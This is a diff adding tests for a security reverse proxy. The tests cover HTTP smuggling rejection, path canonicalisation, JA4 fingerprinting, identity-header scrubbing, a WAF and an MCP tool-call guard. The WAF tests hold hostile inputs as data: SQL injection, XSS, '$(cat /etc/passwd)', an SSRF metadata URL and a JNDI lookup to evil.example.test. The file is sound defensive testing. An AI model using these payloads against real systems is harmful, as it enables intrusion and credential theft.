@@ -1,0 +1,407 @@
+namespace veriprox.core
+
+priv fn test_sip_key() -> std.crypto.SipKey {
+    std.crypto.SipKey.from_bytes(b"veriprox-testkey")
+}
+
+/// Helper: synthesize a realistic TLS 1.3 ClientHello record with GREASE, SNI, ALPN `h2`,
+/// supported_versions (TLS 1.3), and signature_algorithms for JA4 testing.
+priv fn build_sample_tls13_client_hello(sni_host: str, cipher_count: u64) -> Vec<u8> {
+    // Build extensions buffer
+    let exts: std.bytes.Bytes = std.bytes.Bytes.new()
+
+    // GREASE extension 0x0a0a (must be ignored by JA4)
+    exts.push_u16_be(0x0a0a)
+    exts.push_u16_be(0)
+
+    // SNI extension (0x0000)
+    if !sni_host.is_empty() {
+        let sni_len = sni_host.len().to_u16()
+        exts.push_u16_be(0x0000)
+        exts.push_u16_be(sni_len + 5)
+        exts.push_u16_be(sni_len + 3)
+        exts.push_byte(0x00)
+        exts.push_u16_be(sni_len)
+        exts.push_str(sni_host)
+    }
+
+    // ALPN extension (0x0010): "h2"
+    exts.push_u16_be(0x0010)
+    exts.push_u16_be(5)
+    exts.push_u16_be(3)
+    exts.push_byte(2)
+    exts.push_str("h2")
+
+    // supported_versions (0x002b): TLS 1.3 (0x0304) + TLS 1.2 (0x0303)
+    exts.push_u16_be(0x002b)
+    exts.push_u16_be(5)
+    exts.push_byte(4)
+    exts.push_u16_be(0x0304)
+    exts.push_u16_be(0x0303)
+
+    // signature_algorithms (0x000d): ecdsa_secp256r1_sha256, rsa_pss_rsae_sha256
+    exts.push_u16_be(0x000d)
+    exts.push_u16_be(6)
+    exts.push_u16_be(4)
+    exts.push_u16_be(0x0403)
+    exts.push_u16_be(0x0804)
+
+    // Extra browser extensions (key_share 0x0033, supported_groups 0x000a)
+    exts.push_u16_be(0x000a)
+    exts.push_u16_be(4)
+    exts.push_u16_be(2)
+    exts.push_u16_be(0x001d)
+    exts.push_u16_be(0x0033)
+    exts.push_u16_be(0)
+
+    // Build ClientHello body
+    let body: std.bytes.Bytes = std.bytes.Bytes.new()
+    body.push_u16_be(0x0303) // legacy TLS 1.2
+    for _ in 0..32u64 { body.push_byte(0x42) } // random
+    body.push_byte(0) // session id len = 0
+
+    // Cipher suites: 1 GREASE + `cipher_count` real ciphers
+    let cs_total = (cipher_count + 1) * 2
+    body.push_u16_be(cs_total.to_u16())
+    body.push_u16_be(0x2a2a) // GREASE
+    let base_ciphers: [u16; 6] = [0x1301, 0x1302, 0x1303, 0xc02b, 0xc02f, 0xcca9]
+    for i in 0..cipher_count {
+        body.push_u16_be(base_ciphers[i % 6])
+    }
+
+    // Compression methods: 1 byte [0x00]
+    body.push_byte(1)
+    body.push_byte(0)
+
+    // Extensions length + bytes
+    body.push_u16_be(exts.len().to_u16())
+    body.push_bytes(exts.view_of())
+
+    // Handshake header (type 0x01 + u24 len)
+    let hs: std.bytes.Bytes = std.bytes.Bytes.new()
+    hs.push_byte(0x01)
+    let blen = body.len()
+    hs.push_byte(((blen >> 16) & 0xff).to_u8())
+    hs.push_byte(((blen >> 8) & 0xff).to_u8())
+    hs.push_byte((blen & 0xff).to_u8())
+    hs.push_bytes(body.view_of())
+
+    // TLS record header (0x16 Handshake, 0x0301, len)
+    let rec: std.bytes.Bytes = std.bytes.Bytes.new()
+    rec.push_byte(0x16)
+    rec.push_u16_be(0x0301)
+    rec.push_u16_be(hs.len().to_u16())
+    rec.push_bytes(hs.view_of())
+    std.bytes.Bytes.into_vec(move rec)
+}
+
+test "http1 framing parses valid requests and rejects smuggling vectors" {
+    let lim = LimitsConfig {}
+
+    // Valid GET keep-alive
+    let ok_raw = "GET /api/v1/items?page=2 HTTP/1.1\r\nHost: api.example.com\r\nUser-Agent: curl/8.0\r\n\r\n"
+    let parsed = parse_http1_head(ok_raw, lim)?
+    assert parsed.method == "GET"
+    assert parsed.target == "/api/v1/items?page=2"
+    assert parsed.host == "api.example.com"
+    assert parsed.framing == .NoBody
+    assert parsed.keep_alive
+
+    // CL + TE smuggling conflict MUST be rejected
+    let cl_te = "POST /api HTTP/1.1\r\nHost: api.example.com\r\nContent-Length: 5\r\nTransfer-Encoding: chunked\r\n\r\n"
+    let r1 = try parse_http1_head(cl_te, lim)
+    assert r1 == .Err(.SmugglingClTeConflict)
+
+    // Duplicate conflicting Content-Length MUST be rejected
+    let dup_cl = "POST /api HTTP/1.1\r\nHost: api.example.com\r\nContent-Length: 5\r\nContent-Length: 10\r\n\r\n"
+    let r2 = try parse_http1_head(dup_cl, lim)
+    assert r2 == .Err(.ConflictingContentLength)
+
+    // Space before colon smuggling MUST be rejected
+    let sp_colon = "GET / HTTP/1.1\r\nHost : api.example.com\r\n\r\n"
+    let r3 = try parse_http1_head(sp_colon, lim)
+    assert r3 == .Err(.HeaderNameWhitespace)
+
+    // Bare LF line ending MUST be rejected
+    let bare_lf = "GET / HTTP/1.1\nHost: api.example.com\r\n\r\n"
+    let r4 = try parse_http1_head(bare_lf, lim)
+    assert r4 == .Err(.BareLineEnding)
+
+    // Missing Host in HTTP/1.1 MUST be rejected
+    let no_host = "GET / HTTP/1.1\r\nUser-Agent: x\r\n\r\n"
+    let r5 = try parse_http1_head(no_host, lim)
+    assert r5 == .Err(.MissingHost)
+
+    // Chunked body decoding
+    let chunked = decode_chunked_body("5\r\nhello\r\n6\r\n world\r\n0\r\n\r\n", 1024, 4096)?
+    assert std.text.from_utf8(chunked)? == "hello world"
+}
+
+test "anti-evasion canonicalizer normalizes paths and rejects evasion" {
+    let ok = canonicalize_target("/api/./v1//users?a=1&b=hello+world")?
+    assert ok.path == "/api/v1/users"
+    assert !ok.has_duplicate_query_keys
+    assert ok.query_params.len() == 2
+
+    // Duplicate query keys flagged for parameter smuggling check
+    let dup = canonicalize_target("/api?id=1&ID=2")?
+    assert dup.has_duplicate_query_keys
+
+    // Double encoding (%252e) rejected
+    assert (try canonicalize_target("/api/%252e%252e/admin")) == .Err(.DoubleEncodingDetected)
+
+    // Encoded path separator (%2f) rejected
+    assert (try canonicalize_target("/webhooks%2finternal")) == .Err(.EncodedPathSeparator)
+
+    // Traversal (.. and %2e%2e) rejected
+    assert (try canonicalize_target("/api/../secret")) == .Err(.PathTraversalEscape)
+    assert (try canonicalize_target("/api/%2e%2e/secret")) == .Err(.PathTraversalEscape)
+
+    // Null byte & backslash rejected
+    assert (try canonicalize_target("/api/%00admin")) == .Err(.NullByte)
+    assert (try canonicalize_target(r"/api\admin")) == .Err(.BackslashInPath)
+}
+
+test "config validation enforces never_public_hosts and Redacted secrets never leak" {
+    // Public route on `admin.example.com` violates `never_public_hosts`
+    let bad_cfg = ProxyConfig {
+        routes: [
+            RouteConfig {
+                id: "oops-public-admin",
+                hosts: ["admin.example.com"],
+                gate: SecurityGateConfig { r#type: "public" },
+                upstream: .Some(UpstreamConfig { endpoints: ["127.0.0.1:9001"] }),
+            },
+        ],
+    }
+    let report = validate_config(bad_cfg)
+    assert !report.ok
+    assert report.issues.len() == 1
+    assert report.issues[0].code == "never_public_host_violation"
+
+    // `std.Redacted<str>` NEVER prints plaintext secret via `Show` / interpolation
+    let sec = RuntimeSecret.new("CLOUDFLARE_TUNNEL_SECRET", "super-secret-token-xyz-999")
+    let formatted = "${sec.value}"
+    assert !formatted.contains("super-secret-token-xyz-999")
+    assert sec.value.eq_str("super-secret-token-xyz-999")
+}
+
+test "trie IpTable and RadixMap route matching, deny_paths, gates, and scrubbing" {
+    let cfg = ProxyConfig {
+        trust: TrustConfig {
+            owner_cidrs: ["192.0.2.0/24", "127.0.0.1/32"],
+            internal_cidrs: ["198.51.100.0/24", "192.0.2.0/24"],
+            tunnel_cidrs: ["127.0.0.1/32"],
+        },
+        routes: [
+            RouteConfig {
+                id: "owner-console",
+                hosts: ["console.internal.example.com"],
+                path_prefixes: ["/"],
+                deny_paths: ["/secret"],
+                methods: ["GET", "POST"],
+                gate: SecurityGateConfig { r#type: "owner_only" },
+                require_host_eq_sni: true,
+                scrub_identity_headers: true,
+                upstream: .Some(UpstreamConfig { endpoints: ["127.0.0.1:9001"] }),
+            },
+        ],
+    }
+    let router = CompiledRouter.compile(cfg)?
+
+    assert router.match_route("console.internal.example.com", "/dash", "GET") == .Matched(0)
+    assert router.match_route("console.internal.example.com", "/secret/keys", "GET") == .DeniedPath(0)
+    assert router.match_route("console.internal.example.com", "/dash", "DELETE") == .MethodNotAllowed(0)
+
+    // Owner CIDR allowed; public RFC 5737 peer denied; SNI mismatch denied 421
+    let e_ok = router.explain("console.internal.example.com", "/dash", "GET", "192.0.2.42", .Some("console.internal.example.com"), false, .None)
+    assert e_ok.decision == "allow_forward" && e_ok.status_code == 200
+
+    let e_deny = router.explain("console.internal.example.com", "/dash", "GET", "203.0.113.5", .Some("console.internal.example.com"), false, .None)
+    assert e_deny.decision == "deny_gate" && e_deny.status_code == 403
+
+    let e_sni = router.explain("console.internal.example.com", "/dash", "GET", "192.0.2.42", .Some("other.example.com"), false, .None)
+    assert e_sni.decision == "deny_gate" && e_sni.status_code == 421
+
+    // Mandatory identity-header scrubbing
+    let dirty: Vec<HeaderPair> = [
+        HeaderPair { name: "Host", value: "console.internal.example.com" },
+        HeaderPair { name: "X-Authentik-Username", value: "spoofed-admin" },
+        HeaderPair { name: "Remote-User", value: "root" },
+        HeaderPair { name: "X-Remote-Groups", value: "admins" },
+        HeaderPair { name: "X-WEBAUTH-USER", value: "owner" },
+        HeaderPair { name: "X-Pgadmin-User", value: "dba@example.com" },
+        HeaderPair { name: "X-Forwarded-For", value: "127.0.0.1" },
+        HeaderPair { name: "Accept", value: "application/json" },
+    ]
+    let clean = scrub_identity_headers(dirty, true)
+    assert clean.len() == 2
+    assert clean[0].name == "Host"
+    assert clean[1].name == "Accept"
+}
+
+test "TLS ClientHello JA4 parser and spoofed browser UA detection" {
+    let ch_bytes = build_sample_tls13_client_hello("app.example.com", 6)
+    let parsed = parse_tls_client_hello(ch_bytes.view_of())
+    assert parsed.is_some()
+    let .Some(ch) = parsed else { fail std.NotFound {} }
+    assert ch.sni == .Some("app.example.com")
+    assert ch.alpn_first == "h2"
+    assert ch.ja4.starts_with("t13d0606h2_")
+
+    // Real Chrome headers -> VerifiedBrowser
+    let browser_hdrs: Vec<HeaderPair> = [
+        HeaderPair { name: "User-Agent", value: "Mozilla/5.0 Chrome/131.0.0.0 Safari/537.36" },
+        HeaderPair { name: "Accept-Language", value: "en-US,en;q=0.9" },
+        HeaderPair { name: "Accept-Encoding", value: "gzip, br" },
+        HeaderPair { name: "Sec-Fetch-Mode", value: "navigate" },
+    ]
+    let p_browser = profile_client("GET", 1, browser_hdrs, .Some(ch))
+    assert p_browser.client_class == "verified_browser"
+    assert !p_browser.spoofed_ua
+
+    // Script spoofing Chrome UA without browser headers -> SpoofedBrowserUa
+    let spoof_hdrs: Vec<HeaderPair> = [
+        HeaderPair { name: "User-Agent", value: "Mozilla/5.0 Chrome/131.0.0.0 Safari/537.36" },
+    ]
+    let p_spoof = profile_client("GET", 1, spoof_hdrs, .None)
+    assert p_spoof.client_class == "spoofed_browser_ua"
+    assert p_spoof.spoofed_ua
+
+    // AI crawler
+    let ai_hdrs: Vec<HeaderPair> = [
+        HeaderPair { name: "User-Agent", value: "ClaudeBot/1.0" },
+    ]
+    let p_ai = profile_client("GET", 1, ai_hdrs, .None)
+    assert p_ai.client_class == "ai_agent_crawler"
+}
+
+test "Day-0 O(n) WAF catches SQLi, XSS, CMDi, SSRF, JSON bombs, and proto pollution" {
+    assert detect_sqli("' OR '1'='1").is_some()
+    assert detect_sqli("1 UNION SELECT username,password FROM users").is_some()
+    assert detect_sqli("admin'; DROP TABLE sessions;--").is_some()
+    assert detect_sqli("hello-world-42").is_none()
+
+    assert detect_xss("<script>alert(1)</script>").is_some()
+    assert detect_xss("javascript:alert(document.cookie)").is_some()
+    assert detect_xss("<img src=x onerror=alert(1)>").is_some()
+    assert detect_xss("plain safe text").is_none()
+
+    assert detect_cmdi_ssrf_traversal("http://169.254.169.254/latest/meta-data/").is_some()
+    assert detect_cmdi_ssrf_traversal("$(cat /etc/passwd)").is_some()
+    assert detect_cmdi_ssrf_traversal(r"${jndi:ldap://evil.example.test/a}").is_some()
+    assert detect_cmdi_ssrf_traversal("/api/v1/items/123").is_none()
+
+    // Positive-security iterative JSON schema checks
+    let schema = JsonSchemaConfig { max_json_depth: 3, max_json_keys: 5, block_proto_pollution: true }
+    assert validate_json_schema_body(r#"{"ok":true,"n":1}"#, schema).is_none()
+    assert validate_json_schema_body(r#"{"a":{"b":{"c":{"d":1}}}}"#, schema).is_some()
+    assert validate_json_schema_body(r#"{"__proto__":{"isAdmin":true}}"#, schema).is_some()
+    assert validate_json_schema_body(r#"{"a":1,"b":2,"c":3,"d":4,"e":5,"f":6}"#, schema).is_some()
+}
+
+test "Anti-agent-swarm shield: trap poisoning, concurrency, loop breaker, budget, and MCP jsonrpc" {
+    let swarm_cfg = SwarmConfig {
+        enabled: true,
+        max_in_flight: 2,
+        max_principal_in_flight: 1,
+        request_cost: 10,
+        principal_budget_per_window: 50,
+        window_secs: 60,
+        loop_detect_max_repeats: 3,
+        trap_paths: ["/.env", "/wp-admin"],
+        mcp: .Some(McpPolicyConfig {
+            enabled: true,
+            allowed_tools: ["search_docs"],
+            denied_tools: ["exec_shell"],
+        }),
+    }
+    let sh = SwarmShield.new(test_sip_key(), 99)?
+
+    // MCP JSON-RPC guard allows `search_docs` and blocks `exec_shell`
+    let mcp_ok = r#"{"jsonrpc":"2.0","id":1,"method":"tools/call","params":{"name":"search_docs","arguments":{"q":"blood"}}}"#
+    let mcp_bad = r#"{"jsonrpc":"2.0","id":2,"method":"tools/call","params":{"name":"exec_shell","arguments":{"cmd":"id"}}}"#
+    assert inspect_mcp_jsonrpc(mcp_ok, swarm_cfg.mcp ?? McpPolicyConfig {}) is .Allowed { .. }
+    assert inspect_mcp_jsonrpc(mcp_bad, swarm_cfg.mcp ?? McpPolicyConfig {}) is .Blocked { .. }
+
+    // Concurrency ceiling (max_principal_in_flight = 1)
+    let p1 = derive_cluster_principal("198.51.100.10", "t13d01")
+    let (a1, slot1) = sh.check_and_acquire("r1", swarm_cfg, p1, "POST", "/mcp", mcp_ok, 1000)
+    assert a1 == .Allow && slot1
+    let (a2, slot2) = sh.check_and_acquire("r1", swarm_cfg, p1, "POST", "/mcp", mcp_ok, 1001)
+    assert a2 is .Throttle { .. } && !slot2
+    // Release slot + charge extra upstream cost
+    sh.release_and_charge("r1", p1, slot1, 200, 0)
+
+    // Trap path poisons the /24+JA4 cluster and immediately aborts even subsequent benign paths
+    let attacker = derive_cluster_principal("203.0.113.44", "t13d99")
+    let (trap_act, _) = sh.check_and_acquire("r1", swarm_cfg, attacker, "GET", "/.env", [], 1002)
+    assert trap_act == .Abort
+    // Different IP in SAME /24 + same JA4 is ALSO poisoned (Sybil-resistant!)
+    let sybil = derive_cluster_principal("203.0.113.88", "t13d99")
+    let (sybil_act, _) = sh.check_and_acquire("r1", swarm_cfg, sybil, "GET", "/api", [], 1003)
+    assert sybil_act == .Abort
+}
+
+test "linear ForwardPermit and RedactedAuditLog enforce end-to-end redaction and slot release" {
+    let cfg = default_standalone_config("127.0.0.1:9001")
+    let router = CompiledRouter.compile(cfg)?
+    let waf = WafState.new(test_sip_key(), 128, 64)
+    let swarm = SwarmShield.new(test_sip_key(), 7)?
+
+    let req = IncomingRequest {
+        method: "GET",
+        raw_target: "/api/items?token=SECRET_OAUTH_TOKEN&page=1",
+        version_minor: 1,
+        host: "api.example.com",
+        headers: [
+            HeaderPair { name: "Host", value: "api.example.com" },
+            HeaderPair { name: "Authorization", value: "Bearer SUPER_SECRET_BEARER" },
+            HeaderPair { name: "X-Authentik-Username", value: "spoofed" },
+        ],
+        body: [],
+        peer_ip: "127.0.0.1",
+        sni: .None,
+        via_tunnel: false,
+        verified_access_sub: .None,
+        tls_hello: .None,
+        now_ms: 5000,
+    }
+
+    let out = evaluate_request_pipeline(router, mut waf, mut swarm, req)
+    match move out {
+        .Ok(permit) => {
+            // Identity header scrubbed BEFORE upstream sees it
+            let scrubbed = permit.scrubbed_headers()
+            for i in 0..scrubbed.len() {
+                assert !is_identity_header(scrubbed[i].name)
+            }
+            // Linear permit MUST be consumed -> emits linear RedactedAuditLog
+            let audit = permit.complete(mut waf, mut swarm, router.config.trust, 200, 0, 120, 5001)
+            let json = audit.into_json()
+            assert !json.contains("SUPER_SECRET_BEARER")
+            assert !json.contains("SECRET_OAUTH_TOKEN")
+            assert json.contains("[REDACTED]")
+        }
+        .Err(rej) => {
+            let audit = rej.into_audit()
+            audit.suppress()
+            assert false
+        }
+    }
+}
+
+/// **Blood Idiom: `@budget(max_heap_allocs: 0)` hot-path allocation gate!**
+/// Guarantees benign WAF prefilter and header/query security checks perform ZERO heap allocations.
+@budget(max_heap_allocs: 0)
+priv fn check_zero_alloc_hot_path(path: str, hdr: str, qparam: str) -> bool {
+    let clean = waf_prefilter_is_clean(path)
+    let id_hdr = is_identity_header(hdr)
+    let sens_hdr = is_sensitive_header(hdr, [])
+    let sens_q = is_sensitive_query_param(qparam, [])
+    clean && id_hdr && !sens_hdr && sens_q
+}
+
+test "hot-path WAF prefilter and security classifiers allocate zero heap bytes" {
+    assert check_zero_alloc_hot_path("/api/v1/catalog/items/42", "X-Authentik-Email", "access_token")
+}
